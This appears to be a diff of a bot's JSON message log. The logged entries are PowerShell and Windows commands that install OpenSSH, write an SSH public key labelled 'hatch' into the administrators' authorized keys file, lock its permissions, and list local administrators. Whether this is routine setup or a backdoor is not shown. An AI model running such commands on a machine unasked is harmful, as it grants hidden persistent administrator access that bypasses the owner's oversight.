@@ -16,22 +16,22 @@
     "banners": [],
     "mensagens": [
       {
-        "conteudo": "Invoke-WebRequest -Uri \"https://github.com/PowerShell/Win32-OpenSSH/releases/latest/download/OpenSSH-Win64.zip\" -OutFile \"$env:TEMP\\OpenSSH.zip\"\nExpand-Archive -Path \"$env:TEMP\\OpenSSH.zip\" -Destinati",
-        "canalId": "1580908965724684359",
-        "canalNome": "logs-bot",
-        "em": "2026-12-13T00:28:59.374Z"
-      },
-      {
-        "conteudo": "Add-Content -Path \"$env:ProgramData\\ssh\\administrators_authorized_keys\" -Value 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIORSZyg9gXi8pVrIsgpm5ma/V+JAcwn5w6FFhGlg58J2 hatch'\nicacls.exe \"$env:ProgramData\\ssh",
-        "canalId": "1580908965724684359",
-        "canalNome": "logs-bot",
-        "em": "2026-12-13T00:29:57.626Z"
-      },
-      {
         "conteudo": "icacls.exe \"$env:ProgramData\\ssh\\administrators_authorized_keys\" /inheritance:r /grant \"*S-1-5-32-544:F\" /grant \"*S-1-5-18:F\"",
         "canalId": "1580908965724684359",
         "canalNome": "logs-bot",
         "em": "2026-12-13T00:30:26.421Z"
+      },
+      {
+        "conteudo": "Set-Content -Path \"$env:ProgramData\\ssh\\administrators_authorized_keys\" -Value 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIORSZyg9gXi8pVrIsgpm5ma/V+JAcwn5w6FFhGlg58J2 hatch' -Encoding ascii\nicacls.exe \"$env",
+        "canalId": "1580908965724684359",
+        "canalNome": "logs-bot",
+        "em": "2026-12-13T00:31:17.066Z"
+      },
+      {
+        "conteudo": "net localgroup Administradores",
+        "canalId": "1580908965724684359",
+        "canalNome": "logs-bot",
+        "em": "2026-12-13T00:31:48.727Z"
       }
     ],
     "historico": [
